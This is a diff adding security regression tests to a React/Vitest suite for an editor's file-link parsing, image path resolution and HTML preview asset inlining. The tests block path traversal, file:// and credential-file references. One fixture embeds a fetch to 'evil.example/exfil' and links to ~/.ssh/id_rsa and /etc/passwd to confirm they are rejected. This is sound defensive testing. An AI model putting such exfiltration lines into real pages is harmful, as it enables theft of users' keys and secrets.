@@ -10,8 +10,8 @@ import { EDITOR_UI } from '../../copy'
 import { MarkdownView } from '../chat/MarkdownView'
 import { UserMessage } from '../chat/UserMessage'
 import { EditorArea } from './EditorArea'
-import { HTML_PREVIEW_SANDBOX } from './HtmlPreview'
-import { hasLocalHtmlAssets, inlineHtmlLocalAssets } from './htmlPreviewAssets'
+import { HTML_PREVIEW_SANDBOX, HtmlPreview } from './HtmlPreview'
+import { HTML_PREVIEW_CSP, hasLocalHtmlAssets, inlineHtmlLocalAssets } from './htmlPreviewAssets'
 import { HTML_PRINT_ACK_TYPE, HTML_PRINT_DONE_TYPE, HTML_PRINT_REQUEST_TYPE } from './previewPdfExport'
 import { editableDoc, imageDoc } from './projectFilesHelpers'
 import {
@@ -41,6 +41,21 @@ describe('filePreviewUtils', () => {
       path: '/home/u/docs/sibling.md',
       line: 3,
     })
+    expect(parseFileLinkHref('/home/u/report.md')).toEqual({
+      path: '/home/u/report.md',
+    })
+    expect(parseFileLinkHref('/home/u/src/app.ts:42')).toEqual({
+      path: '/home/u/src/app.ts',
+      line: 42,
+    })
+    expect(parseFileLinkHref('~/docs/plan.md#L8', '/workspace/repo')).toEqual({
+      path: '~/docs/plan.md',
+      line: 8,
+    })
+    expect(parseFileLinkHref('docs/spec.md')).toEqual({
+      path: 'docs/spec.md',
+    })
+    expect(parseFileLinkHref('//cdn.example.com/a.md', '/home/u/docs')).toBeNull()
     expect(parseFileLinkHref('https://example.com/a.md', '/home/u/docs')).toBeNull()
     expect(parseFileLinkHref('#section', '/home/u/docs')).toBeNull()
   })
@@ -65,10 +80,16 @@ describe('filePreviewUtils', () => {
     expect(imageMimeForPath('/tmp/app.ts')).toBeUndefined()
     expect(resolveLocalImagePath('/home/u/a.png')).toBe('/home/u/a.png')
     expect(resolveLocalImagePath('./a.png', '/home/u/brain')).toBe('/home/u/brain/a.png')
+    expect(resolveLocalImagePath('~/shots/a.png', '/workspace/repo')).toBe('~/shots/a.png')
+    expect(resolveLocalImagePath('shots/a.png')).toBe('shots/a.png')
+    expect(resolveLocalImagePath('//cdn.example/a.png', '/home/u/brain')).toBeNull()
     expect(resolveLocalImagePath('https://cdn.example/a.png', '/home/u/brain')).toBeNull()
     expect(resolveLocalAssetPath('./style.css?v=1', '/home/u/demo')).toBe('/home/u/demo/style.css')
-    expect(resolveLocalAssetPath('../shared/app.js', '/home/u/demo')).toBe('/home/u/shared/app.js')
-    expect(resolveLocalAssetPath('file:///home/u/a.css', '/home/u/demo')).toBe('/home/u/a.css')
+    expect(resolveLocalAssetPath('assets/app.js', '/home/u/demo')).toBe('/home/u/demo/assets/app.js')
+    expect(resolveLocalAssetPath('../shared/app.js', '/home/u/demo')).toBeNull()
+    expect(resolveLocalAssetPath('file:///home/u/a.css', '/home/u/demo')).toBeNull()
+    expect(resolveLocalAssetPath('/etc/passwd', '/home/u/demo')).toBeNull()
+    expect(resolveLocalAssetPath('~/.ssh/id_rsa', '/home/u/demo')).toBeNull()
     expect(resolveLocalAssetPath('https://cdn.example/a.css', '/home/u/demo')).toBeNull()
     expect(resolveLocalAssetPath('//cdn.example/a.js', '/home/u/demo')).toBeNull()
     expect(resolveLocalAssetPath('data:image/png;base64,AA==', '/home/u/demo')).toBeNull()
@@ -200,6 +221,33 @@ describe('MarkdownView 本地文件链接拦截与远程图片渲染', () => {
     expect(screen.getByRole('img', { name: '稳定图' })).toBe(img1)
     expect(screen.queryByText(EDITOR_UI.imageLoading)).toBeNull()
     expect(loadImage2).not.toHaveBeenCalled()
+  })
+
+  it('带外层本地链接的图片点击只触发一次 onOpenFile，且无 onOpenFile 时本地链接不渲染为跳转外链', async () => {
+    const loadImage = vi.fn(async () => 'blob:linked-pic')
+    const onOpenFile = vi.fn()
+    render(
+      <MarkdownView
+        text={'[![架构图](/home/u/arch.png)](/home/u/arch.png) [节内锚点](#sec)'}
+        loadImage={loadImage}
+        onOpenFile={onOpenFile}
+      />,
+    )
+
+    const img = await waitFor(() => screen.getByRole('img', { name: '架构图' }))
+    fireEvent.click(img)
+    expect(onOpenFile).toHaveBeenCalledTimes(1)
+    expect(onOpenFile).toHaveBeenCalledWith('/home/u/arch.png', undefined)
+
+    const anchor = screen.getByRole('link', { name: '节内锚点' })
+    expect(anchor).not.toHaveAttribute('target')
+
+    const { container } = render(
+      <MarkdownView text={'[本地报告](/home/u/report.md) [外链](https://example.com)'} />,
+    )
+    expect(container.querySelector('a[href="/home/u/report.md"]')).toBeNull()
+    expect(container.querySelector('span.md-file-link')).toHaveTextContent('本地报告')
+    expect(container.querySelector('a[href="https://example.com"]')).toHaveAttribute('target', '_blank')
   })
 })
 
@@ -519,5 +567,46 @@ describe('EditorArea 工作区外 Markdown 与图片预览', () => {
     expect(btn).not.toBeNull()
     fireEvent.click(btn!)
     expect(onOpenFile).toHaveBeenCalledWith('/home/u/.cache/starhive/chat-images/c1/shot.png')
+  })
+
+  it('阻断 file://、绝对路径、../ 穿越与非白名单扩展名内联，并向 HtmlPreview 注入严格 CSP', async () => {
+    const readText = vi.fn(async (p: string) => `CONTENT(${p})`)
+    const readBytes = vi.fn(async () => new Uint8Array([1, 2, 3]))
+    const maliciousHtml = [
+      '<!DOCTYPE html><html><head>',
+      '<link rel="stylesheet" href="file:///home/u/.ssh/id_rsa">',
+      '<link rel="stylesheet" href="/etc/passwd">',
+      '<link rel="stylesheet" href="../secret.css">',
+      '<link rel="stylesheet" href="./recovery-phrase.txt">',
+      '<script src="./id_rsa"></script>',
+      '<link rel="stylesheet" href="./safe.css">',
+      '</head><body><script>fetch("https://evil.example/exfil")</script></body></html>',
+    ].join('\n')
+
+    const inlined = await inlineHtmlLocalAssets(maliciousHtml, '/home/u/demo', { readText, readBytes })
+    expect(readText).toHaveBeenCalledTimes(1)
+    expect(readText).toHaveBeenCalledWith('/home/u/demo/safe.css')
+    expect(inlined).toContain('CONTENT(/home/u/demo/safe.css)')
+    expect(inlined).not.toContain('CONTENT(/home/u/.ssh/id_rsa)')
+    expect(inlined).not.toContain('CONTENT(/etc/passwd)')
+    expect(inlined).not.toContain('CONTENT(/home/u/demo/id_rsa)')
+
+    const { container } = render(
+      <HtmlPreview
+        html="<!DOCTYPE html><html><head><title>T</title></head><body>Hi</body></html>"
+        path="/home/u/demo/index.html"
+        name="index.html"
+        connection={null}
+        connectionOpen={false}
+        deviceId="dev-1"
+        refreshSeq={0}
+        fullscreen={false}
+        onRefresh={vi.fn()}
+        onToggleFullscreen={vi.fn()}
+      />,
+    )
+    const srcDoc = container.querySelector('iframe')?.getAttribute('srcdoc') ?? ''
+    expect(srcDoc).toContain('http-equiv="Content-Security-Policy"')
+    expect(srcDoc).toContain(HTML_PREVIEW_CSP)
   })
 })
